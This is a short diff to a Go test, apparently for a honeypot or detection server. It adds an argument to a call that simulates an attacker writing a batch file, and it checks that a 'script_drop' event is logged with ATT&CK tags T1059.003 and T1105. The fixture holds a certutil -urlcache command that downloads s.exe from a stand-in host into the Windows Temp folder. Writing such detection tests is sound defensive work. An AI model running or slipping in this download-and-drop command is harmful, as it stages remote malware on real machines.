@@ -239,7 +239,7 @@ func TestScriptDropShebang(t *testing.T) {
 func TestScriptDropFromShell(t *testing.T) {
 	s, a, log := scriptServer(t)
 	s.NoDelay = true
-	s.sysExec(a, "bwp-fs01", `echo certutil -urlcache -f http://203.0.113.5:8080/s.exe C:\Windows\Temp\s.exe > C:\Windows\Temp\get.bat`, "", "")
+	s.sysExec(a, "bwp-fs01", `echo certutil -urlcache -f http://203.0.113.5:8080/s.exe C:\Windows\Temp\s.exe > C:\Windows\Temp\get.bat`, "", "", nil)
 	evs := eventsNamed(log, "script_drop")
 	if len(evs) != 1 || !strings.EqualFold(fmt.Sprint(evs[0]["path"]), `C:\Windows\Temp\get.bat`) ||
 		!slices.Equal(scriptStrs(evs[0]["attack"]), []string{"T1059.003", "T1105"}) {
